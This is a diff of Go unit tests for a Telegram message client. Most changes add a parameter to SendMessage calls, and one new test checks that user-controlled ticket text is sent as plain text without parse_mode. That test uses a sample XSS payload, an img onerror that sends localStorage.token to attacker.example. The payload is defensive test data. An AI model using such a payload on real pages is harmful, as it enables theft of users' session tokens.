@@ -31,7 +31,7 @@ func TestTelegramSendMessageRequest(t *testing.T) {
 	defer srv.Close()
 
 	c := newTelegramClient(srv.URL)
-	mid, err := c.SendMessage(context.Background(), token, 42, "hello")
+	mid, err := c.SendMessage(context.Background(), token, 42, 0, "hello")
 	if err != nil {
 		t.Fatal(err)
 	}
@@ -43,6 +43,18 @@ func TestTelegramSendMessageRequest(t *testing.T) {
 	}
 	if gotBody["chat_id"] != float64(42) || gotBody["text"] != "hello" || gotBody["disable_web_page_preview"] != true {
 		t.Fatalf("body %+v", gotBody)
+	}
+	// 用户可控的正文原样当纯文本发出：不声明 parse_mode，HTML / Markdown 标记不会被 Telegram 当格式
+	// （工单主题与正文会进管理员群组；带 parse_mode 时一段 <b> 或 [x](y) 就能改变消息外观，链接还能伪装）
+	if _, ok := gotBody["parse_mode"]; ok {
+		t.Fatalf("不该带 parse_mode：%+v", gotBody)
+	}
+	evil := `<img src=x onerror="fetch('https://attacker.example/x?t='+localStorage.token)">`
+	if _, err := c.SendMessage(context.Background(), token, 42, 0, evil); err != nil {
+		t.Fatal(err)
+	}
+	if gotBody["text"] != evil || gotBody["disable_web_page_preview"] != true {
+		t.Fatalf("正文应原样纯文本发出：%+v", gotBody)
 	}
 }
 
@@ -181,7 +193,7 @@ func TestTelegramAPIErrors(t *testing.T) {
 		}))
 		defer srv.Close()
 		c := newTelegramClient(srv.URL)
-		_, err := c.SendMessage(context.Background(), token, 1, "x")
+		_, err := c.SendMessage(context.Background(), token, 1, 0, "x")
 		if err == nil {
 			t.Fatalf("status %d: expected error", tc.status)
 		}
@@ -205,7 +217,7 @@ func TestTelegramConnFailureHidesToken(t *testing.T) {
 	srv.Close()
 
 	c := newTelegramClient(url)
-	_, err := c.SendMessage(context.Background(), token, 1, "hi")
+	_, err := c.SendMessage(context.Background(), token, 1, 0, "hi")
 	if err == nil {
 		t.Fatal("expected error")
 	}
@@ -230,7 +242,7 @@ func TestTelegramTruncateText(t *testing.T) {
 
 	long := strings.Repeat("字", 5000)
 	c := newTelegramClient(srv.URL)
-	if _, err := c.SendMessage(context.Background(), token, 1, long); err != nil {
+	if _, err := c.SendMessage(context.Background(), token, 1, 0, long); err != nil {
 		t.Fatal(err)
 	}
 	if textLen != 4096 {
@@ -253,7 +265,7 @@ func TestTelegramSendMessageLargeEscapedResponse(t *testing.T) {
 	defer srv.Close()
 
 	c := newTelegramClient(srv.URL)
-	mid, err := c.SendMessage(context.Background(), token, -100, "x")
+	mid, err := c.SendMessage(context.Background(), token, -100, 0, "x")
 	if err != nil {
 		t.Fatal(err)
 	}
@@ -271,7 +283,7 @@ func TestTelegramUnparsableSuccessIsPermanentError(t *testing.T) {
 			_, _ = io.WriteString(w, body)
 		}))
 		c := newTelegramClient(srv.URL)
-		_, err := c.SendMessage(context.Background(), token, 1, "x")
+		_, err := c.SendMessage(context.Background(), token, 1, 0, "x")
 		srv.Close()
 		te, ok := err.(*TelegramError)
 		if !ok {
